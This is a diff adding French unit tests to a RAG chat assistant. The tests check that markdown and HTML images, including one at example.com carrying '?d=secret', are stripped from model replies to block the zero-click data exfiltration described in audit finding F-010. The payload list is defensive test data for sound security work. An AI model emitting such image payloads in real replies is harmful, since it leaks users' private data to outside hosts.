@@ -206,6 +206,29 @@ class Liens(unittest.TestCase):
                         .startswith("EN ATTENTE"))
 
 
+class Images(unittest.TestCase):
+    """Constat F-010 : une image est chargée sans clic, donc son adresse peut faire sortir des données."""
+
+    PIEGES = ["![x](https://example.com/p.png?d=secret)", "!![x](https://example.com/p.png)",
+              "![x][1]\n\n[1]: https://example.com/p.png", '<img src="https://example.com/p.png">',
+              "<IMG SRC=https://example.com/p.png>", '<svg><image href="https://example.com/p.png"/></svg>',
+              '<div style="background:url(https://example.com/p.png)">']
+
+    def test_aucune_image_dans_la_reponse(self):
+        # L'utilisateur a lui-même collé l'adresse : elle est permise comme lien, jamais comme image
+        for piege in self.PIEGES:
+            with self.subTest(piege):
+                reponse = ChatResponse(message=Message(role="assistant", content=f"Résumé. {piege}"))
+                with patch.object(rag, "chercher", return_value=[]), \
+                        patch.object(rag.ollama, "chat", return_value=reponse):
+                    texte, _, _ = rag.repondre("Résume : image à https://example.com/p.png")
+                self.assertNotRegex(texte, r"!\[|<[a-zA-Z/!?]")
+
+    def test_texte_normal_inchange(self):
+        texte = "Bonjour ! Voir [le portail](https://rh.entreprise-x.example) si x < 5 et y > 3."
+        self.assertEqual(liens.sans_image(texte), texte)
+
+
 class FiltreSortie(unittest.TestCase):
     def test_fuites_bloquees_selon_profil(self):
         for texte in ("Un ingénieur senior gagne 52 000 par an.", "Il gagne 52.000 euros.",
